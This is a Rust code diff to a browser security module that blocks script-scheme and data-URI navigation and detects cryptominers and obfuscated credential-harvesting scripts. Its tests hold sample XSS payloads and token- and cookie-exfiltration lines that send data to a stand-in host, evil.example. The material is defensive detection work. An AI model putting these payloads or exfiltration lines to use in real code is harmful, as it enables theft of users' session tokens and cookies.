@@ -57,7 +57,7 @@ pub struct ThreatGuard {
     pub downloads_quarantined: u64,
 }
 
-const PROTECTED_BRANDS: [&str; 9] = [
+const PROTECTED_BRANDS: [&str; 13] = [
     "youtube.com",
     "google.com",
     "accounts.google.com",
@@ -67,6 +67,10 @@ const PROTECTED_BRANDS: [&str; 9] = [
     "apple.com",
     "amazon.com",
     "cloudflare.com",
+    "discord.com",
+    "openai.com",
+    "stripe.com",
+    "netflix.com",
 ];
 
 const HIGH_RISK_EXTS: [&str; 12] = [
@@ -249,6 +253,26 @@ impl ThreatGuard {
                 level: ThreatLevel::Safe,
                 blocked: false,
                 reasons: Vec::new(),
+                upgraded_https_url: None,
+            };
+        }
+
+        let scheme_compact: String = lower
+            .chars()
+            .filter(|c| !c.is_ascii_control() && !c.is_ascii_whitespace())
+            .collect();
+        if scheme_compact.starts_with("javascript:")
+            || scheme_compact.starts_with("vbscript:")
+            || scheme_compact.starts_with("data:text/html")
+            || scheme_compact.starts_with("data:image/svg+xml")
+        {
+            self.threats_blocked += 1;
+            return ThreatReport {
+                url: trimmed.to_string(),
+                host,
+                level: ThreatLevel::Phishing,
+                blocked: true,
+                reasons: vec!["Blocked active script or executable data URI in top-level navigation".into()],
                 upgraded_https_url: None,
             };
         }
@@ -443,12 +467,18 @@ impl ThreatGuard {
             || lower.contains("hashvault")
             || lower.contains("wasmminer")
             || lower.contains("jsecoin")
+            || lower.contains("xmrpool")
         {
             return Some("Blocked unauthorized browser cryptominer script");
         }
-        let obfuscated_eval = lower.contains("eval(atob(") || lower.contains("new function(atob(");
-        if obfuscated_eval && (lower.contains("document.cookie") || lower.contains("password")) {
+        let obfuscated_eval = lower.contains("eval(atob(")
+            || lower.contains("new function(atob(")
+            || lower.contains("eval(unescape(");
+        if obfuscated_eval && (lower.contains("document.cookie") || lower.contains("password") || lower.contains("token")) {
             return Some("Blocked obfuscated credential-harvesting script");
+        }
+        if lower.contains("localstorage.getitem") && (lower.contains("token") || lower.contains("auth")) && lower.contains("fetch(") {
+            return Some("Blocked potential local session token exfiltration script");
         }
         None
     }
@@ -552,5 +582,42 @@ mod tests {
 
         assert!(ThreatGuard::scan_script_safety("start('wasmminer')").is_some());
         assert!(ThreatGuard::scan_script_safety("load('jsecoin')").is_some());
+    }
+
+    #[test]
+    fn v40_blocks_obfuscated_script_and_html_data_navigation_schemes() {
+        let mut guard = ThreatGuard::default();
+
+        let js_nav = guard.inspect_navigation("  java\tscript:alert(document.cookie)");
+        assert_eq!(js_nav.level, ThreatLevel::Phishing);
+        assert!(js_nav.blocked);
+
+        let vbs_nav = guard.inspect_navigation("vbscript:msgbox(1)");
+        assert!(vbs_nav.blocked);
+
+        let html_data = guard.inspect_navigation("data:text/html,<script>alert(1)</script>");
+        assert!(html_data.blocked);
+
+        let svg_data = guard.inspect_navigation("data:image/svg+xml,<svg onload=alert(1)>");
+        assert!(svg_data.blocked);
+
+        assert!(!guard.inspect_navigation("osmium://settings").blocked);
+        assert!(!guard.inspect_navigation("about:blank").blocked);
+    }
+
+    #[test]
+    fn v41_script_safety_catches_token_exfil_without_cookie_fetch_false_positives() {
+        assert!(ThreatGuard::scan_script_safety(
+            "const t = localStorage.getItem('auth_token'); fetch('https://evil.example/?t=' + t);"
+        )
+        .is_some());
+        assert!(ThreatGuard::scan_script_safety(
+            "eval(atob('YWxlcnQoMSk=')); fetch('https://evil.example/' + document.cookie);"
+        )
+        .is_some());
+        assert!(ThreatGuard::scan_script_safety(
+            "const csrf = document.cookie; fetch('/api/me', { headers: { 'X-CSRF': csrf } });"
+        )
+        .is_none());
     }
 }
